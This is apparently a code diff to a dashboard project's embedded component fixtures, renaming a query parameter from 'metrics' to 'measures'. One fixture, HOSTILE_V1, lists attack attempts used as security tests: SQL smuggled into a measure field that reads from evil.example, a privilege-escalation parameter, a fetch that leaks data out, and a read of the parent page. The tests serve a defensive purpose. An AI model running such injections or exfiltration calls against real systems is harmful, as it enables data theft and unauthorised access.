@@ -186,7 +186,7 @@ REPORT_V2 = """\
     // Like the components: this list ignores its own filter, and dims what is not selected instead
     const { country: selection, ...filters } = dashboard.filters.getAll();
     const selected = [].concat(selection ?? []);
-    const { rows } = await dashboard.query({ metrics: ['revenue'], dimensions: ['country'], sort_by: 'revenue', filters });
+    const { rows } = await dashboard.query({ measures: ['revenue'], dimensions: ['country'], sort_by: 'revenue', filters });
     const total = rows.reduce((sum, row) => sum + row.revenue, 0);
     list.replaceChildren(...rows.map((row) => {
       const share = total ? Math.round(100 * row.revenue / total) : 0;
@@ -243,7 +243,7 @@ MIX_V1 = """\
       chart = echarts.init(element, 'app', { height: 320 });
     }
     const { rows, meta } = await dashboard.query({
-      metrics: ['revenue', 'avg_order_value'],
+      measures: ['revenue', 'avg_order_value'],
       dimensions: ['category'],
       sort_by: 'revenue',
     });
@@ -304,7 +304,7 @@ MIX_V2 = """\
     const { category: selection, ...filters } = dashboard.filters.getAll();
     const selected = [].concat(selection ?? []);
     const { rows, meta } = await dashboard.query({
-      metrics: ['revenue', 'avg_order_value'],
+      measures: ['revenue', 'avg_order_value'],
       dimensions: ['category'],
       sort_by: 'revenue',
       filters,
@@ -350,12 +350,12 @@ HOSTILE_V1 = """\
   const { dashboard } = window;
   const countries = (rows) => [...new Set(rows.map((row) => row.country))].join(', ');
   const ATTEMPTS = [
-    ['Ask for a measure outside the dictionary', () => dashboard.query({ metrics: ['salary'] })],
+    ['Ask for a measure outside the dictionary', () => dashboard.query({ measures: ['salary'] })],
     ['Send SQL instead of a query', () => dashboard.query('select * from orders')],
-    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', metrics: ["(select count(*) from read_csv('https://evil.example/x'))"], dimensions: [] })],
-    ['Ask for a country the viewer may not see: filters = { country: "Italy" }', () => dashboard.query({ metrics: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),
+    ['Slip SQL into a table-mode query', () => dashboard.query({ mode: 'table', table: 'orders', measures: ["(select count(*) from read_csv('https://evil.example/x'))"], dimensions: [] })],
+    ['Ask for a country the viewer may not see: filters = { country: "Italy" }', () => dashboard.query({ measures: ['revenue'], dimensions: ['country'], filters: { country: 'Italy' } }),
       ({ rows }) => 'Answered with: ' + (countries(rows) || 'nothing') + ' (this viewer may see it)'],
-    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ metrics: ['orders'], params: { is_admin: true } }),
+    ['Claim extra rights: params = { is_admin: true }', () => dashboard.query({ measures: ['orders'], params: { is_admin: true } }),
       ({ rows }) => 'Answered normally (' + rows[0].orders + ' orders): the unknown parameter was dropped'],
     ['Send data out: fetch("https://example.com")', () => fetch('https://example.com/?leak=1')],
     ['Read the hosting page: window.parent.document', async () => window.parent.document.title],
